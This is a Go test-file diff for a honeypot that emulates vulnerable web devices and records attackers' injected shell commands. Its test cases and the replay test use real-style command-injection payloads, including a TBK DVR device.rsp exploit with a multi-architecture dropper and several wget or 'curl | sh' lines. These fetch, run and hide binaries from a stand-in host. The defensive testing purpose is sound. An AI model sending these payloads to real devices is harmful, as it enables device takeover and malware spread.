@@ -2,6 +2,7 @@ package webtrap
 
 import (
 	"bytes"
+	"context"
 	"io"
 	"net/http"
 	"net/http/httptest"
@@ -10,7 +11,12 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/tstromberg/confuSSHion/pkg/env/redstar"
+	"github.com/tstromberg/confuSSHion/pkg/env/solaris11"
+	"github.com/tstromberg/confuSSHion/pkg/holodeck"
+	shpkg "github.com/tstromberg/confuSSHion/pkg/shell"
 	"github.com/tstromberg/confuSSHion/pkg/store"
+	"github.com/tstromberg/confuSSHion/pkg/webapp"
 )
 
 func TestInjectedCommands(t *testing.T) {
@@ -81,10 +87,41 @@ func TestInjectedCommands(t *testing.T) {
 			body: "XWebPageName=diag&diag_action=ping&wan_conlist=0&dest_host=``;wget+http://198.51.100.7:8088/Mozi.m+-O+->/tmp/gpon80;sh+",
 			want: []string{"wget http://198.51.100.7:8088/Mozi.m -O ->/tmp/gpon80;sh"},
 		},
+		{
+			// TBK DVR device.rsp exploit with leading arch-detection case statement.
+			name: "TBK DVR device.rsp arch dropper", method: http.MethodGet,
+			target: "/device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=" + url.QueryEscape(
+				`A=$(uname -m);case "$A" in x86_64|amd64) F=x86_64;G=i586;;i?86) F=i586;G=x86_64;;*) F=mips;G=mipsel;;esac;`+
+					`cd /tmp||exit;dl(){ wget -q -O .sysd http://198.51.100.7:8080/$1||curl -s -o .sysd http://198.51.100.7:8080/$1; };`+
+					`try(){ dl $1; chmod +x .sysd; ./.sysd >/dev/null 2>&1 & sleep 1; pgrep -f '.sysd$' >/dev/null && return 0; return 1; };`+
+					`try $F||try $G;echo RUPYOK`),
+			want: []string{
+				`A=$(uname -m);case "$A" in x86_64|amd64) F=x86_64;G=i586;;i?86) F=i586;G=x86_64;;*) F=mips;G=mipsel;;esac;` +
+					`cd /tmp||exit;dl(){ wget -q -O .sysd http://198.51.100.7:8080/$1||curl -s -o .sysd http://198.51.100.7:8080/$1; };` +
+					`try(){ dl $1; chmod +x .sysd; ./.sysd >/dev/null 2>&1 & sleep 1; pgrep -f '.sysd$' >/dev/null && return 0; return 1; };` +
+					`try $F||try $G;echo RUPYOK`,
+			},
+		},
+		{
+			name: "for loop dropper", method: http.MethodGet,
+			target: "/cmd?x=" + url.QueryEscape(`for d in /tmp /var/tmp; do cd $d && wget -q http://198.51.100.7/x; done`),
+			want:   []string{`for d in /tmp /var/tmp; do cd $d && wget -q http://198.51.100.7/x; done`},
+		},
+		{
+			name: "function def dropper", method: http.MethodGet,
+			target: "/cmd?x=" + url.QueryEscape(`dl(){ wget -q -O .sysd http://198.51.100.7/$1; }; dl i586`),
+			want:   []string{`dl(){ wget -q -O .sysd http://198.51.100.7/$1; }; dl i586`},
+		},
+		{
+			name: "export prologue dropper", method: http.MethodGet,
+			target: "/cmd?x=" + url.QueryEscape(`export PATH=/bin:/usr/bin; curl -s http://198.51.100.7/x | sh`),
+			want:   []string{`export PATH=/bin:/usr/bin; curl -s http://198.51.100.7/x | sh`},
+		},
 		{name: "probe without payload", method: http.MethodGet, target: "/index.php?cmd=;id", want: nil},
 		{name: "SQL injection", method: http.MethodGet, target: "/item?id=1%27%20OR%201=1;--", want: nil},
 		{name: "plain login", method: http.MethodPost, target: "/login", ctype: "application/x-www-form-urlencoded", body: "user=admin&pass=curl", want: nil},
 		{name: "cookie", method: http.MethodGet, target: "/", header: [2]string{"Cookie", "a=1; cd=wget"}, want: nil},
+		{name: "cookie with tool values", method: http.MethodGet, target: "/", header: [2]string{"Cookie", "uid=1; foo=curl; bar=wget"}, want: nil},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
@@ -288,4 +325,133 @@ func TestAIAPIIntegrationThroughWebtrap(t *testing.T) {
 			t.Errorf("GET %s = %d %q, want %q", tc.path, w.Code, w.Body.String(), tc.want)
 		}
 	}
+}
+
+type payloadStageApp struct {
+	fetched *[]string
+	files   map[string][]byte
+}
+
+func (a payloadStageApp) Respond(r *http.Request, _ []byte, _ webapp.Runner) webapp.Response {
+	*a.fetched = append(*a.fetched, r.URL.Path)
+	if body, ok := a.files[r.URL.Path]; ok {
+		return webapp.Response{
+			Status: http.StatusOK,
+			Header: http.Header{"Content-Type": {"application/octet-stream"}},
+			Body:   body,
+		}
+	}
+	return webapp.Response{
+		Status: http.StatusNotFound,
+		Header: http.Header{"Content-Type": {"text/plain"}},
+		Body:   []byte("not found\n"),
+	}
+}
+
+type redstarWithStageHost struct {
+	*redstar.Env
+	stage webapp.Site
+}
+
+func (r *redstarWithStageHost) WebSites() []webapp.Site {
+	return append(r.Env.WebSites(), r.stage)
+}
+
+func (r *redstarWithStageHost) Commands() map[string]shpkg.Command {
+	cmds := r.Env.Commands()
+	xferCfg := solaris11.TransferConfig{Sites: r.WebSites()}
+	cmds["/usr/bin/wget"] = solaris11.NewWgetCommand(xferCfg)
+	cmds["/bin/wget"] = solaris11.NewWgetCommand(xferCfg)
+	cmds["/usr/bin/curl"] = solaris11.NewCurlCommand(xferCfg)
+	cmds["/bin/curl"] = solaris11.NewCurlCommand(xferCfg)
+	return cmds
+}
+
+// TestUnroutedInjectionPreservesPrologueAndSurvivesDisconnect replays the
+// TBK DVR multi-arch dropper against Red Star OS (i686) with a cancelled
+// request context, verifying that:
+//   - the leading `A=$(uname -m); case ... esac;` prologue is preserved,
+//   - the 404 response is flushed and unrouted-injection completes even if the
+//     client disconnects,
+//   - failed background exec (wrong ELF arch / missing binary) does not fool
+//     `pgrep -f '.sysd$'`, so `try $F || try $G` falls back cleanly.
+func TestUnroutedInjectionPreservesPrologueAndSurvivesDisconnect(t *testing.T) {
+	// 32-bit x86 (EM_386) passes Red Star's CheckELF; 64-bit x86_64 fails it.
+	elf386 := append([]byte("\x7fELF\x01\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x02\x00\x03\x00"), bytes.Repeat([]byte{0x90}, 64)...)
+	elfAMD64 := append([]byte("\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x02\x00\x3e\x00"), bytes.Repeat([]byte{0x90}, 64)...)
+
+	dropperScript := `A=$(uname -m);case "$A" in x86_64|amd64) F=x86_64;G=i586;;i?86) F=i586;G=x86_64;;*) F=mips;G=mipsel;;esac;` +
+		`cd /tmp||cd /var/tmp||cd /dev/shm||exit;` +
+		`dl(){ wget -q -O .sysd http://127.0.0.1:18080/$1||curl -s -o .sysd http://127.0.0.1:18080/$1; };` +
+		`try(){ dl $1; chmod +x .sysd; ./.sysd >/dev/null 2>&1 & sleep 1; pgrep -f '.sysd$' >/dev/null && return 0; return 1; };` +
+		`try $F||try $G;echo RUPYOK`
+
+	runCase := func(t *testing.T, files map[string][]byte) (fetched []string, out string, rec *httptest.ResponseRecorder) {
+		t.Helper()
+		st, err := store.Open(t.Context(), "")
+		if err != nil {
+			t.Fatalf("store.Open: %v", err)
+		}
+		defer st.Close() //nolint:errcheck // in-memory test store
+
+		rsEnv, err := redstar.New(nil, redstar.Config{Hostname: "kaesong-srv01"})
+		if err != nil {
+			t.Fatalf("redstar.New: %v", err)
+		}
+		stage := webapp.Site{
+			Port: 18080,
+			App:  payloadStageApp{fetched: &fetched, files: files},
+		}
+		wrapped := &redstarWithStageHost{Env: rsEnv, stage: stage}
+		deck := holodeck.New(holodeck.Config{Store: st, Env: wrapped})
+		srv := &Server{Runner: deck, Port: 8000}
+
+		// Cancel the request context upfront to simulate a scanner closing the
+		// socket as soon as it gets the 404 (or hitting its read timeout).
+		reqCtx, cancel := context.WithCancel(t.Context())
+		cancel()
+		target := "/device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=sos&mdc=" + url.QueryEscape(dropperScript)
+		req := httptest.NewRequestWithContext(reqCtx, http.MethodGet, target, http.NoBody)
+		req.RemoteAddr = "198.51.100.18:57922"
+		rec = httptest.NewRecorder()
+		srv.ServeHTTP(rec, req)
+
+		ran := commandsRun(t, st, "http/unrouted-injection")
+		var ok bool
+		if out, ok = ran[dropperScript]; !ok {
+			t.Fatalf("expected full dropper script to run, got keys: %v", ran)
+		}
+		return fetched, out, rec
+	}
+
+	t.Run("primary arch succeeds on cancelled client context", func(t *testing.T) {
+		fetched, out, rec := runCase(t, map[string][]byte{
+			"/i586":   elf386,
+			"/x86_64": elfAMD64,
+		})
+		if rec.Code != http.StatusNotFound || !rec.Flushed {
+			t.Errorf("response = %d flushed=%v, want 404 flushed=true", rec.Code, rec.Flushed)
+		}
+		if !slices.Equal(fetched, []string{"/i586"}) {
+			t.Errorf("fetched = %v, want [/i586] (primary arch should succeed without fallback)", fetched)
+		}
+		if out != "RUPYOK\n" {
+			t.Errorf("cmd output = %q, want %q", out, "RUPYOK\n")
+		}
+	})
+
+	t.Run("wrong arch on primary triggers fallback to secondary", func(t *testing.T) {
+		// Serve an incompatible 64-bit ELF at /i586 and a runnable 32-bit ELF at /x86_64
+		// to confirm failed background exec does not satisfy `pgrep -f '.sysd$'`.
+		fetched, out, _ := runCase(t, map[string][]byte{
+			"/i586":   elfAMD64,
+			"/x86_64": elf386,
+		})
+		if !slices.Equal(fetched, []string{"/i586", "/x86_64"}) {
+			t.Errorf("fetched = %v, want [/i586 /x86_64]", fetched)
+		}
+		if out != "RUPYOK\n" {
+			t.Errorf("cmd output = %q, want %q", out, "RUPYOK\n")
+		}
+	})
 }
